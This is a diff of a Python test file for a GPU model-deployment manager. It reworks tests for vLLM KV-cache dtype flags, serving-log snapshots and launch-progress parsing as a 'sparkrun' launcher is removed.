+    from backend.models.Drate_infrince.flags import NCCL_TUNABLES
 
     for name in (
         "NCCL_PROTO", "NCCL_ALGO", "NCCL_MIN_NCHANNELS", "NCCL_MAX_NCHANNELS",
@@ -3778,14 +2999,6 @@ def test_no_nccl_default_is_shipped(tmp_path):
 # -- the KV cache DTYPE, which the gate priced and the launcher could not ask for
 
 
-def _vllm_recipe(tmp_path, **kw):
-    return recipes.synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "vllm", 8192, 16, "m",
-        port=8101, gpu_memory_utilization=0.5, kv_cache_memory_bytes=8 << 30,
-        recipe_dir=tmp_path, **kw
-    ).content
-
-
 def test_the_width_the_gate_sized_with_reaches_the_engine(tmp_path):
     """End to end, through the manager: the whole point of the field.
 
@@ -3801,10 +3014,9 @@ def test_the_width_the_gate_sized_with_reaches_the_engine(tmp_path):
         fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 40960, 1,
         kv_dtype="fp8",
     )
-    assert wait_for(lambda: manager.adapter.recipes)
-    body = manager.adapter.recipes[0]
-    assert "kv_cache_dtype: fp8" in body
-    assert "--kv-cache-dtype {kv_cache_dtype}" in body
+    assert wait_for(lambda: manager.adapter.launches)
+    argv = manager.adapter.launches[0]
+    assert argv[argv.index("--kv-cache-dtype") + 1] == "fp8"
     # ...and it is on the record, so a coordinator restart relaunches at the
     # same width rather than at the runtime's default.
     assert d.kv_dtype == "fp8"
@@ -3856,39 +3068,10 @@ def test_a_width_alongside_a_custom_command_refuses(tmp_path):
         )
 
 
-def test_the_model_default_kv_dtype_passes_no_flag(tmp_path):
-    """Today's behaviour, and it must not change. `fp16` in derate's
-    vocabulary means "the model's own", which is exactly the case where
-    passing nothing is right."""
-    for kv in (None, "auto", "fp16", "bf16"):
-        assert "--kv-cache-dtype" not in _vllm_recipe(tmp_path, kv_dtype=kv), kv
-
-
-def test_fp8_reaches_the_launch_command_and_the_defaults_block(tmp_path):
-    """The bug this closes: the fit gate halves `kv_bytes_per_token` for fp8
-    and approves a context on that basis, then passes only the halved BYTE
-    budget. The engine filled it with fp16 entries and the operator silently
-    got half the context the gate promised. Width and cap now both travel."""
-    body = _vllm_recipe(tmp_path, kv_dtype="fp8")
-    assert "--kv-cache-dtype {kv_cache_dtype}" in body
-    assert "kv_cache_dtype: fp8" in body
-    # Its partner is still there: a cap without a width was the whole problem.
-    assert "--kv-cache-memory-bytes {kv_cache_memory_bytes}" in body
-
-
-def test_a_dtype_this_build_cannot_request_raises_before_a_recipe_exists(tmp_path):
-    """`fit/kv.py::KV_ELEM_BYTES` prices int8 and fp32; this image's
-    `CacheConfig` accepts neither. Silently dropping the flag is the failure
-    mode -- the gate would already have believed it."""
-    for kv in ("int8", "fp32", "nonsense"):
-        with pytest.raises(ValueError):
-            _vllm_recipe(tmp_path, kv_dtype=kv)
-
-
 def test_the_refusal_names_what_a_runtime_cannot_be_told(tmp_path):
     """Same shape as speculative_refusal and graph_capture_refusal: asked
     before a launch, never discovered by one."""
-    from backend.models.deploy.flags import kv_cache_dtype_refusal
+    from backend.models.Drate_infrince.flags import kv_cache_dtype_refusal
 
     assert kv_cache_dtype_refusal("vllm", "fp8") is None
     assert kv_cache_dtype_refusal("vllm", "fp16") is None
@@ -3905,7 +3088,7 @@ def test_the_accepted_values_come_from_the_image_not_a_changelog():
     """`VLLM_KV_CACHE_DTYPES` was read off the pinned image's own
     CacheConfig. Everything derate can RENDER must be in it, or the launch
     dies at load having cleared every gate."""
-    from backend.models.deploy.flags import (
+    from backend.models.Drate_infrince.flags import (
         VLLM_KV_CACHE_DTYPES, _KV_DTYPE_TO_VLLM, render_kv_cache_dtype,
     )
     for key, rendered in _KV_DTYPE_TO_VLLM.items():
@@ -3939,26 +3122,6 @@ def test_only_the_newest_failed_logs_are_kept(tmp_path):
     assert (kept_dir / ("%s.log" % dep.deployment_id)).exists()
 
 
-def test_a_serving_deployment_is_snapshotted_to_disk_while_it_is_up(tmp_path):
-    """log_lines stops being fed at READY, so without this the backend's own
-    output while serving lives nowhere until something goes wrong and asks
-    for it -- which is exactly the moment a wedged or rebooting host cannot
-    answer the ask."""
-    probe = FakeProbe()
-    manager = make_manager(tmp_path, probe=probe)
-    manager.adapter.log_tail = "INFO nominal: serving at 40 tok/s"
-    dep = manager.launch(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 8192, 64
-    )
-    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
-
-    manager.tick()
-    snapshot = manager.serving_log_dir / ("%s.log" % dep.deployment_id)
-    assert wait_for(snapshot.exists), "no serving-log snapshot was written"
-    assert "nominal: serving at 40 tok/s" in snapshot.read_text()
-    manager.close()
-
-
 def test_reconcile_does_not_restart_the_retention_clock_on_a_settled_record(tmp_path):
     """`store.purge_expired` keys TERMINAL_RETENTION_S off the file's mtime --
     "a record's file is rewritten on every state change, so its mtime is
@@ -3975,7 +3138,7 @@ def test_reconcile_does_not_restart_the_retention_clock_on_a_settled_record(tmp_
     manager.stop(dep.deployment_id)
     assert wait_for(lambda: manager.get(dep.deployment_id).state in TERMINAL)
 
-    path = next(pathlib.Path(tmp_path).rglob("%s.json" % dep.deployment_id))
+    path = next(Path(tmp_path).rglob("%s.json" % dep.deployment_id))
     settled_at = path.stat().st_mtime
     os.utime(path, (settled_at - 7200, settled_at - 7200))
     aged = path.stat().st_mtime
@@ -4023,184 +3186,6 @@ def test_the_in_memory_records_are_capped_the_same_way_disk_is(tmp_path):
     )
 
 
-def test_a_kept_log_is_never_visible_half_written(tmp_path):
-    """`Path.write_text` creates the file empty and fills it afterwards, so a
-    reader landing in that window gets a truncated log with nothing to say so
-    -- and `log_tail` reads these files from a request thread while the
-    snapshot timer rewrites them from its own.
-
-    Caught as a flake first: the cadence test below read `st_mtime` as soon as
-    the path existed and got the CREATE time, then saw the file change 1.3ms
-    later when the content landed. The fix is the same one
-    `deploy/store.py` already uses for a deployment record.
-    """
-    from backend.models.deploy.manager import _atomic_log_write
-
-    path = tmp_path / "d-1.log"
-    _atomic_log_write(path, "INFO first\n")
-    assert path.read_text() == "INFO first\n"
-
-    # A write that dies partway leaves the previous answer standing, rather
-    # than an empty or half-filled file where a log used to be.
-    import os as _os
-
-    real_replace = _os.replace
-
-    def boom(src, dst):
-        raise OSError("disk full")
-
-    _os.replace = boom
-    try:
-        with pytest.raises(OSError):
-            _atomic_log_write(path, "INFO second, never lands\n")
-    finally:
-        _os.replace = real_replace
-
-    assert path.read_text() == "INFO first\n", "the old log survived"
-    # And nothing was left behind for _prune_serving_logs to trip over.
-    assert list(tmp_path.glob(".tmp-*")) == []
-
-
-def test_the_write_in_flight_is_not_mistaken_for_a_kept_log(tmp_path):
-    """`_prune_serving_logs` globs `*.log` and keeps the newest N. A temp
-    file named `*.log` would be counted as one of them -- and could evict a
-    real snapshot."""
-    from backend.models.deploy.manager import _atomic_log_write
-    import tempfile as _tempfile
-
-    seen = []
-    real = _tempfile.mkstemp
-
-    def spy(**kwargs):
-        seen.append(kwargs.get("suffix"))
-        return real(**kwargs)
-
-    _tempfile.mkstemp = spy
-    try:
-        _atomic_log_write(tmp_path / "d-1.log", "x\n")
-    finally:
-        _tempfile.mkstemp = real
-    assert seen and not any((sfx or "").endswith(".log") for sfx in seen)
-
-
-def test_the_serving_snapshot_is_not_retaken_every_tick(tmp_path):
-    """A `sparkrun logs` round trip to every serving deployment on every 5s
-    health tick is a cost nobody asked to pay per model. Cadence is its own
-    clock, controlled here rather than by real sleeps."""
-    from backend.models.deploy.manager import SERVING_LOG_SNAPSHOT_S
-
-    class FakeClock:
-        def __init__(self, start: float) -> None:
-            self.now = start
-
-        def __call__(self) -> float:
-            return self.now
-
-    clock = FakeClock(1_000_000.0)
-    probe = FakeProbe()
-    manager = make_manager(tmp_path, probe=probe, clock=clock)
-    manager.adapter.log_tail = "INFO first snapshot"
-    dep = manager.launch(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 8192, 64
-    )
-    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
-
-    manager.tick()
-    snapshot = manager.serving_log_dir / ("%s.log" % dep.deployment_id)
-    assert wait_for(snapshot.exists)
-    written_at = snapshot.stat().st_mtime
-
-    # Well inside the cadence window: a second tick right away must not
-    # re-read the backend.
-    manager.adapter.log_tail = "INFO should not be written yet"
-    manager.tick()
-    time.sleep(0.1)  # a wrongly-dispatched snapshot thread a chance to land
-    assert snapshot.stat().st_mtime == written_at
-    assert "should not be written yet" not in snapshot.read_text()
-
-    clock.now += SERVING_LOG_SNAPSHOT_S + 1
-    manager.tick()
-    assert wait_for(lambda: "should not be written yet" in snapshot.read_text())
-    manager.close()
-
-
-def test_archive_log_falls_back_to_the_serving_snapshot_when_the_buffer_is_empty(tmp_path):
-    """A deployment that crashes after READY has an empty in-memory buffer --
-    it stops being fed at that transition -- so without the rolling snapshot
-    the failed-launches archive would hold only the state machine's own
-    sentence, never the runtime's own output. The post-mortem's own read, run
-    right as the backend goes, sees nothing here on purpose: a real crash
-    often leaves an unreachable host or a container whose log the next
-    attempt has already truncated, which is the case this is standing in
-    for."""
-    from backend.models.deploy.manager import FAILED_LOG_DIR
-
-    probe = FakeProbe()
-    manager = make_manager(tmp_path, probe=probe, poll_interval_s=0.01)
-    dep = manager.launch(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 8192, 64
-    )
-    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
-
-    manager.adapter.log_tail = "CUDA error: an illegal memory access was encountered"
-    manager.tick()
-    snapshot = manager.serving_log_dir / ("%s.log" % dep.deployment_id)
-    assert wait_for(snapshot.exists), "no serving-log snapshot was written"
-
-    manager.adapter.log_tail = ""
-    probe.kill(dep.backend_url)
-    manager.tick()
-    manager.tick()
-    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.FAILED)
-
-    kept = tmp_path / FAILED_LOG_DIR / ("%s.log" % dep.deployment_id)
-    assert wait_for(kept.exists), "the failed launch kept no log"
-    assert "illegal memory access" in kept.read_text()
-    # Spent once it is folded into the failed deployment's own archive.
-    assert not snapshot.exists()
-    manager.close()
-
-
-def test_a_serving_log_snapshot_survives_a_control_plane_restart_the_crash_did_not(
-    tmp_path,
-):
-    """The hole this whole mechanism exists to close: a crash concurrent with
-    the control plane itself going down. reconcile() resolves a record's
-    state from evidence alone (see _evidence) and never calls _archive_log,
-    so without a snapshot already on disk from before the crash, nothing
-    survives to explain it."""
-    registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    first = make_manager(tmp_path, registry=registry)
-    first.adapter.log_tail = "CUDA error: an illegal memory access was encountered"
-    dep = first.launch(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 8192, 64
-    )
-    assert wait_for(lambda: first.get(dep.deployment_id).state is S.READY)
-
-    first.tick()
-    snapshot = first.serving_log_dir / ("%s.log" % dep.deployment_id)
-    assert wait_for(snapshot.exists), "no serving-log snapshot was written"
-    first.close()
-
-    # A fresh process: no buffer, and a container this adapter never launched
-    # so is_running() reports it gone -- what a reboot leaves behind.
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
-    probe = FakeProbe(healthy_by_default=False)
-    second = DeploymentManager(
-        adapter, registry, state_dir=tmp_path, probe_fn=probe,
-        autostart=False, ready_poll_interval_s=0.01, ready_timeout_s=5.0,
-    )
-    adopted = second.reconcile()
-
-    assert adopted == []
-    assert second.get(dep.deployment_id).state in (S.FAILED, S.STOPPED)
-
-    answer = second.log_tail(dep.deployment_id)
-    assert answer["source"] == "snapshot", answer
-    assert any("illegal memory access" in line for line in answer["lines"]), answer
-    second.close()
-
-
 def test_a_state_dir_that_cannot_be_written_does_not_fail_the_launch(tmp_path):
     """Losing the evidence is bad; reporting that as the launch's own failure,
     on a launch that already failed, is worse."""
@@ -4222,11 +3207,6 @@ def test_a_state_dir_that_cannot_be_written_does_not_fail_the_launch(tmp_path):
 
     assert wait_for(lambda: manager.get(dep.deployment_id).state is S.FAILED)
     assert "stopped answering" in manager.get(dep.deployment_id).last_error
-    # The post-mortem thread deletes this deployment's serving-log snapshot
-    # once it has folded it in, which is what tells us that thread -- and not
-    # just the FAILED transition -- has finished, so log_tail is not racing it.
-    snapshot = manager.serving_log_dir / ("%s.log" % dep.deployment_id)
-    assert wait_for(lambda: not snapshot.exists())
     assert manager.log_tail(dep.deployment_id)["source"] in ("buffer", "read", "none")
 
 
@@ -4343,7 +3323,7 @@ def test_waiting_out_a_busy_node_is_refused_by_name(tmp_path):
 def test_a_failed_launch_hands_the_node_back(tmp_path):
     """Otherwise one bad launch closes the node until the coordinator restarts."""
     manager = make_manager(tmp_path, probe=FakeProbe())
-    manager.adapter.fail_with = LaunchError("sparkrun said no", raw="")
+    manager.adapter.fail_with = LaunchError("spark-01: refused rank 0: no", raw="")
     first = manager.launch(
         fx.LLAMA_3_3_70B, fx.single_node_plan("spark-01"), fx.fits(), "vllm", 8192, 64
     )
@@ -4373,7 +3353,7 @@ def test_compose_hands_in_the_socket_and_agrees_with_the_host_on_the_cache():
     """The same two lines install.sh composes, for the people who use compose.
 
     A node whose compose file omits the socket joins, reports its hardware and
-    then dies inside sparkrun; one that mounts the cache anywhere but the
+    then dies when its agent tries to start a container; one that mounts the cache anywhere but the
     host's own path sends the host's daemon a path that is root's home, and
     downloads every weight again where nothing can see it.
     """
@@ -4473,14 +3453,13 @@ def test_image_starts_on_host_networking_and_answers_agent_health():
         # Preflight confirmed host networking rather than skipping the check.
         assert "host networking confirmed" in logs()
 
-        # /data is laid out and sparkrun's job metadata is inside the volume,
-        # so a restarted container can still find what this node launched.
+        # /data is laid out inside the volume, so a restarted container can
+        # still find what this node launched.
         listing = subprocess.run(
-            ["docker", "exec", name, "sh", "-c", "ls /data; readlink /root/.cache/sparkrun"],
+            ["docker", "exec", name, "sh", "-c", "ls /data"],
             capture_output=True, text=True, timeout=30,
         ).stdout
-        assert "deployments" in listing and "recipes" in listing
-        assert "/data/sparkrun-cache" in listing
+        assert "deployments" in listing
 
         # A restarted container re-resolves its role.
         subprocess.run(["docker", "restart", name], capture_output=True, timeout=90)
@@ -4632,91 +3611,6 @@ def test_probe_rotation_covers_every_deployment_past_the_worker_cap(tmp_path, mo
     )
 
 
-def test_bare_yaml_null_spellings_are_rejected_as_command_values():
-    """'~', '.' and '..' pass no gate: '~' is YAML null and shell home."""
-    from backend.models.deploy.recipes import _check_command_safe
-
-    for bad in ("~", ".", ".."):
-        with pytest.raises(ValueError):
-            _check_command_safe(bad, "model_id")
-    for good in (
-        "meta-llama/Llama-3.3-70B-Instruct",
-        "/data/models/x.gguf",
-        "~/models/llama",
-        "./relative/model-dir",
-        "a",
-    ):
-        _check_command_safe(good, "model_id")
-
-
-# ==========================================================================
-# Acceptance: an operator-chosen placement reaches sparkrun as chosen.
-#
-# Verified against sparkrun 0.2.40 with --dry-run: `--tp`/`--pp` are passed
-# through independently of `--hosts`, and a degree that does not fill the host
-# list is launched as given without complaint. That is why the gateway refuses
-# an under-filled selection itself -- nothing downstream will.
-# ==========================================================================
-
-
-def test_operator_ordered_hosts_reach_sparkrun_in_that_order(tmp_path):
-    """The first node is the pipeline head. Sorting anywhere would move it."""
-    adapter = FakeAdapter(
-        FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / "recipes"
-    )
-    plan = dataclasses.replace(
-        fx.pp2_plan(), node_ids=[fx.SPARK_02.node_id, fx.SPARK_01.node_id]
-    )
-    argv = adapter.render_command(plan, fx.GPT_OSS_120B, "vllm", 65536, 512)
-
-    assert argv[argv.index("--hosts") + 1] == "%s,%s" % (
-        fx.SPARK_02.address,
-        fx.SPARK_01.address,
-    )
-
-
-def test_manual_degrees_reach_both_the_recipe_and_the_command_line(tmp_path):
-    """Keeps manual degrees from quietly becoming a lie.
-
-    Three hops carry them -- the sparkrun CLI flags, the recipe `defaults:`,
-    and the runtime command template -- and a manual degree is only honest if
-    all three agree. If `flags.py` is ever edited, this is what notices.
-    """
-    adapter = FakeAdapter(
-        FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / "recipes"
-    )
-    plan = dataclasses.replace(
-        fx.pp2_plan(),
-        kind=ParallelismKind.TENSOR,
-        tensor_parallel=2,
-        pipeline_parallel=1,
-    )
-    argv = adapter.render_command(plan, fx.GPT_OSS_120B, "vllm", 65536, 512)
-
-    assert argv[argv.index("--tp") + 1] == "2"
-    assert argv[argv.index("--pp") + 1] == "1"
-
-    # `render_command` is pure and writes nothing, so the recipe is
-    # synthesized here rather than read back off disk.
-    recipe = recipes.synthesize(
-        fx.GPT_OSS_120B,
-        plan,
-        "vllm",
-        65536,
-        512,
-        "gpt-oss-120b",
-        port=8100,
-        gpu_memory_utilization=0.90,
-        recipe_dir=tmp_path / "recipes",
-    ).content
-    assert "tensor_parallel: 2" in recipe
-    assert "pipeline_parallel: 1" in recipe
-    # The template has to actually interpolate them, or the flags above are
-    # accepted and silently do nothing.
-    assert "--tensor-parallel-size {tensor_parallel}" in recipe
-    assert "--pipeline-parallel-size {pipeline_parallel}" in recipe
-
-
 # ==========================================================================
 # What a launch is doing while it is doing it.
 #
@@ -4739,95 +3633,30 @@ def test_a_launch_failure_is_explained_from_a_literal_marker():
     assert progress.explain_failure("EngineCore failed to start.") is None
 
 
-def test_preflight_refuses_only_a_container_with_no_docker_socket(tmp_path, monkeypatch):
-    from backend.models.deploy import progress, sparkrun
-
-    dockerenv = tmp_path / ".dockerenv"
-    dockerenv.write_text("")
-    sock = tmp_path / "docker.sock"
-    monkeypatch.setattr(sparkrun, "_DOCKERENV", dockerenv)
-    monkeypatch.setattr(sparkrun, "_DOCKER_SOCK", sock)
-    adapter = sparkrun.SparkrunAdapter(recipe_dir=tmp_path / "recipes")
-    with pytest.raises(sparkrun.DockerUnreachable) as err:
-        adapter.preflight()
-    assert str(err.value) == progress.DOCKER_UNREACHABLE
-    sock.write_text("")
-    assert adapter.preflight() is None
-
-
-def test_the_launcher_and_the_runtime_are_read_for_their_own_phases():
-    """Both halves of the window, from the strings each program really prints.
-
-    sparkrun's are from its installed package, vLLM's from the image this
-    project launches. If either changes wording, this is what notices --
-    which is the whole reason the markers are literals and not a heuristic.
+def test_the_runtime_is_read_for_its_own_phases():
+    """The runtime's half of the window, from the strings the image really
+    prints. If vLLM changes wording, this is what notices -- which is the
+    whole reason the markers are literals and not a heuristic. (The launcher's
+    own phases -- pull, download -- arrive as `LaunchProgress` readings
+    through `on_progress`, never parsed out of text.)
     """
     from backend.models.deploy import progress
 
-    pulling = progress.from_launcher(
-        "Pulling image: ghcr.io/spark-arena/dgx-vllm-eugr-nightly:latest..."
-    )
-    assert pulling.phase == "preparing"
-    # Verbatim. The image reference is the part somebody needs to see.
-    assert pulling.status.startswith("Pulling image: ghcr.io/")
-    assert pulling.source == "sparkrun"
-
-    assert progress.from_launcher(
-        "Ensuring model Qwen/Qwen3-4B-AWQ is available locally..."
-    ).phase == "downloading"
-
     assert progress.from_runtime_log(
-        "INFO [gpu_model_runner.py:2589] Starting to load model Qwen/Qwen3-4B-AWQ..."
+        "INFO [gpu_model_runner.py:2589] Starting to load model Qwen/Qwen3-4B-AWQ...",
+        VLLM_MARKERS,
     ).phase == "loading"
     # Announces that loading finished, so it belongs to what comes next.
-    assert progress.from_runtime_log("Loading weights took 12.34 seconds").phase == "starting"
+    assert progress.from_runtime_log("Loading weights took 12.34 seconds", VLLM_MARKERS).phase == "starting"
     assert progress.from_runtime_log(
-        "INFO Capturing CUDA graphs (mixed prefill-decode, PIECEWISE)"
+        "INFO Capturing CUDA graphs (mixed prefill-decode, PIECEWISE)",
+        VLLM_MARKERS,
     ).phase == "starting"
 
     # The two things that must NOT happen: a line nobody recognises does not
     # become a phase, and does not become a caption either.
-    assert progress.from_runtime_log("WARNING: some unrelated tokenizer notice") is None
-    assert progress.from_launcher("") is None
-
-
-def test_a_real_launch_walks_the_ladder_in_order():
-    """The step headers a real `sparkrun run` prints, in the order it prints them.
-
-    Copied off `sparkrun run <recipe> --hosts ... --dry-run --no-follow` on a
-    non-tty, which is how the manager sees it. This is here because the
-    headers a person actually sees and the format strings inside sparkrun's
-    package are two different sets of words -- the first version of this
-    matched only the second, and would have reported `preparing` through a
-    whole launch.
-    """
-    from backend.models.deploy import progress
-
-    printed = [
-        "[1/6] Preparing",
-        "[2/6] Building image",
-        "[3/6] Distributing resources",
-        "  Ensuring model openai/gpt-oss-120b is available locally...",
-        "[4/6] Syncing tuning configs",
-        "[5/6] Launching vllm runtime",
-        "  Step 1/3: Detecting InfiniBand",
-        "  Step 2/3: Launching container",
-        "  Step 3/3: Executing serve command",
-    ]
-    held = None
-    walked = []
-    for line in printed:
-        held = progress.advance(held, progress.from_launcher(line))
-        walked.append(held.phase)
-
-    assert walked[0] == "preparing"
-    assert walked[3] == "downloading"
-    assert walked[-1] == "loading"
-    # Never backwards, whatever order the headers arrive in. "[4/6] Syncing
-    # tuning configs" lands after the weights and would otherwise walk the
-    # ladder back to `preparing`.
-    ranks = [progress.rank(p) for p in walked]
-    assert ranks == sorted(ranks)
+    assert progress.from_runtime_log("WARNING: some unrelated tokenizer notice", VLLM_MARKERS) is None
+    assert progress.from_runtime_log("", VLLM_MARKERS) is None
 
 
 def test_only_the_shard_loader_reports_a_fraction():
@@ -4844,60 +3673,46 @@ def test_only_the_shard_loader_reports_a_fraction():
         "Loading safetensors checkpoint shards:  33% Completed | 1/3 [00:01<00:02,  1.2s/it]\r"
         "Loading safetensors checkpoint shards:  67% Completed | 2/3 [00:02<00:01,  1.1s/it]"
     )
-    reading = progress.from_runtime_log(frames)
+    reading = progress.from_runtime_log(frames, VLLM_MARKERS)
     assert reading.phase == "loading"
     assert reading.fraction == pytest.approx(2 / 3)
 
     # Every other phase measures nothing, and nothing here invents one for it.
-    assert progress.from_launcher("Pulling image: x:latest...").fraction is None
-    assert progress.from_runtime_log("Capturing CUDA graphs").fraction is None
+    assert progress.from_runtime_log("Capturing CUDA graphs", VLLM_MARKERS).fraction is None
     assert progress.from_runtime_log(
-        "Loading safetensors checkpoint shards: 0/0"
+        "Loading safetensors checkpoint shards: 0/0",
+        VLLM_MARKERS,
     ).fraction is None
 
 
 def test_the_only_estimates_are_the_ones_the_work_made_about_itself():
     """Where "3 minutes left" is allowed to come from.
 
-    Two of a launch's four steps count themselves with a tqdm bar -- the model
-    downloader (`Fetching 16 files`, from huggingface_hub, which sparkrun
-    enables and which reaches us only because the launch output is streamed)
-    and the checkpoint loader. tqdm prints its own remaining time in every
-    frame. The other two steps report no total at all and get no estimate,
-    because one extrapolated here is a number people plan around.
+    The checkpoint loader counts itself with a tqdm bar, and tqdm prints its
+    own remaining time in every frame. The other steps report no total at all
+    and get no estimate, because one extrapolated here is a number people
+    plan around.
     """
     from backend.models.deploy import progress
 
-    fetching = progress.from_launcher(
-        "Fetching 16 files:  19%|#########  | 3/16 [00:45<03:15, 15.0s/it]"
-    )
-    assert fetching.phase == "downloading"
-    assert fetching.fraction == pytest.approx(0.19)
-    assert fetching.eta_s == pytest.approx(195.0)
-
     shards = progress.from_runtime_log(
-        "Loading safetensors checkpoint shards:  45% Completed | 5/11 [00:12<00:14,  1.2s/it]"
+        "Loading safetensors checkpoint shards:  45% Completed | 5/11 [00:12<00:14,  1.2s/it]",
+        VLLM_MARKERS,
     )
     assert shards.eta_s == pytest.approx(14.0)
-    assert progress.from_launcher(
-        "Fetching 4 files:  50%|#####| 2/4 [1:02:11<1:02:11, 3731s/it]"
-    ).eta_s == pytest.approx(3731.0)
+    assert shards.fraction == pytest.approx(5 / 11)
 
     # A bar with nothing to go on yet prints `?`. No estimate is not an
     # estimate of zero.
-    early = progress.from_launcher("Fetching 16 files:   0%|  | 0/16 [00:00<?, ?it/s]")
+    early = progress.from_runtime_log(
+        "Loading safetensors checkpoint shards:   0% Completed | 0/11 [00:00<?, ?it/s]",
+        VLLM_MARKERS,
+    )
     assert early.eta_s is None
     assert early.fraction == 0.0
 
-    # One file's percentage is not the download's. Taking whichever bar frame
-    # arrived last would swing the figure between two different questions.
-    assert progress.from_launcher(
-        "model-00001-of-00016.safetensors:  34%|###| 1.35G/3.95G [00:12<00:23, 112MB/s]"
-    ) is None
-
     # And the steps that count nothing say nothing.
-    assert progress.from_launcher("Pulling image: ghcr.io/x:latest...").eta_s is None
-    assert progress.from_runtime_log("Capturing CUDA graphs").eta_s is None
+    assert progress.from_runtime_log("Capturing CUDA graphs", VLLM_MARKERS).eta_s is None
 
 
 def test_the_launch_log_is_kept_as_it_arrives_and_bar_frames_do_not_fill_it(tmp_path):
@@ -4905,14 +3720,14 @@ def test_the_launch_log_is_kept_as_it_arrives_and_bar_frames_do_not_fill_it(tmp_
 
     They are the same lines the phase classifier is already handed, so keeping
     them costs nothing -- and asking for them again would cost plenty, because
-    `sparkrun logs` follows and cannot be polled. A download redraws its bar
+    the node's log follower cannot be polled. A download redraws its bar
     several times a second, so frames of one bar collapse onto each other:
     without that, a 500-line buffer is a progress bar and nothing else.
     """
     probe = FakeProbe(healthy_by_default=False)
     manager = make_manager(tmp_path, probe=probe)
     manager.adapter.launch_output = [
-        "[2/6] Building image",
+        "spark-01: pulling the image",
         "Fetching 16 files:   6%|#  | 1/16 [00:05<01:15, 5.0s/it]",
         "Fetching 16 files:  12%|##  | 2/16 [00:10<01:10, 5.0s/it]",
         "Fetching 16 files:  19%|### | 3/16 [00:15<01:05, 5.0s/it]",
@@ -4934,7 +3749,7 @@ def test_the_launch_log_is_kept_as_it_arrives_and_bar_frames_do_not_fill_it(tmp_
     assert answer["source"] == "buffer"
     # Both halves of the launch, in the order they happened: the launcher's
     # output and then the container's, which is one story to a reader.
-    assert lines[0] == "[2/6] Building image"
+    assert lines[0] == "spark-01: pulling the image"
     assert lines[-1].endswith("Starting to load model Qwen/Qwen3-30B...")
     # One bar, at its newest frame -- not three.
     frames = [line for line in lines if line.startswith("Fetching 16 files")]
@@ -4965,7 +3780,7 @@ def test_a_phase_never_walks_backwards():
 
 
 def test_the_manager_reports_the_phase_while_it_launches_and_stops_after(tmp_path):
-    """End to end: sparkrun's output, then the container log, then silence.
+    """End to end: the launcher's output, then the container log, then silence.
 
     The manager streams the launch output as it arrives -- the pull and the
     weights happen inside that one call -- and reads the backend's log while
@@ -4998,7 +3813,7 @@ def test_the_manager_reports_the_phase_while_it_launches_and_stops_after(tmp_pat
     probe.healthy_by_default = True
     assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
     assert dep.deployment_id not in manager.progress()
-    # And the follower is shut down with it. `sparkrun logs` is a `tail -f`
+    # And the follower is shut down with it. The node follows the container's log
     # inside the container; one left running holds an exec session open on the
     # node for as long as the model is served.
     assert manager.adapter.streams, "the launch is expected to have followed a log"
@@ -5009,9 +3824,10 @@ def test_the_manager_reports_the_phase_while_it_launches_and_stops_after(tmp_pat
 def test_a_runtime_that_dies_inside_a_live_container_fails_the_launch_now():
     """The thirty-minute failure this box actually produces.
 
-    A solo launch execs the serve command inside a container that sleeps
-    forever. When the engine exits, the container stays up: `check-job` says
-    the workload is running, the port refuses, and the ready wait spends the
+    Under the launcher this replaced, a solo launch exec'd the serve command
+    inside a container that slept forever. When the engine exited, the
+    container stayed up: liveness said
+    the workload was running, the port refused, and the ready wait spent the
     whole of READY_TIMEOUT_S on a process that has already gone. The record
     left behind said "backend did not answer within 1800s: connection
     refused"; the log said the engine refused to start because 49.56 of 121.69
@@ -5021,7 +3837,8 @@ def test_a_runtime_that_dies_inside_a_live_container_fails_the_launch_now():
 
     died = progress.from_runtime_log(
         "(EngineCore pid=350) ERROR 09-07 21:38:43 [core.py:1385] EngineCore "
-        "failed to start."
+        "failed to start.",
+        VLLM_MARKERS,
     )
     assert died.fatal is True
     assert died.status.endswith("EngineCore failed to start.")
@@ -5031,7 +3848,8 @@ def test_a_runtime_that_dies_inside_a_live_container_fails_the_launch_now():
     # printed after the traceback does not undo the traceback.
     after = progress.from_runtime_log(
         "RuntimeError: Engine core initialization failed. See root cause above.\n"
-        "Loading safetensors checkpoint shards:  50% Completed | 1/2"
+        "Loading safetensors checkpoint shards:  50% Completed | 1/2",
+        VLLM_MARKERS,
     )
     assert after.fatal is True
     loading = progress.LaunchProgress("loading", "1/2", fraction=0.5)
@@ -5044,7 +3862,7 @@ def test_a_runtime_that_dies_inside_a_live_container_fails_the_launch_now():
         "WARNING: Unknown vLLM environment variable detected: VLLM_BASE_DIR",
         "(APIServer pid=93) ERROR ... raise ValueError(",
     ):
-        reading = progress.from_runtime_log(line)
+        reading = progress.from_runtime_log(line, VLLM_MARKERS)
         assert reading is None or not reading.fatal, line
 
 
@@ -5064,12 +3882,13 @@ def test_the_tts_server_announces_its_own_death_and_the_marker_is_one_string():
     from backend.models.deploy import progress
     from backend.models.runtimes import tts
 
-    assert tts.FATAL_MARKER in progress._RUNTIME_FATAL
+    assert tts.FATAL_MARKER in TTS_MARKERS.fatal
 
     died = progress.from_runtime_log(
         "2026-09-07 21:38:43,001 ERROR derate.tts "
         + tts.FATAL_MARKER
-        + "\nTraceback (most recent call last):"
+        + "\nTraceback (most recent call last):",
+        TTS_MARKERS,
     )
     assert died.fatal is True
     assert tts.FATAL_MARKER in died.status
@@ -5080,14 +3899,16 @@ def test_the_tts_server_announces_its_own_death_and_the_marker_is_one_string():
     refused = progress.from_runtime_log(
         "2026-09-07 21:38:43,001 ERROR derate.tts %s --tensor-parallel-size 2: "
         "this runtime runs one process on one GPU and cannot shard a "
-        "checkpoint." % tts.FATAL_MARKER
+        "checkpoint." % tts.FATAL_MARKER,
+        TTS_MARKERS,
     )
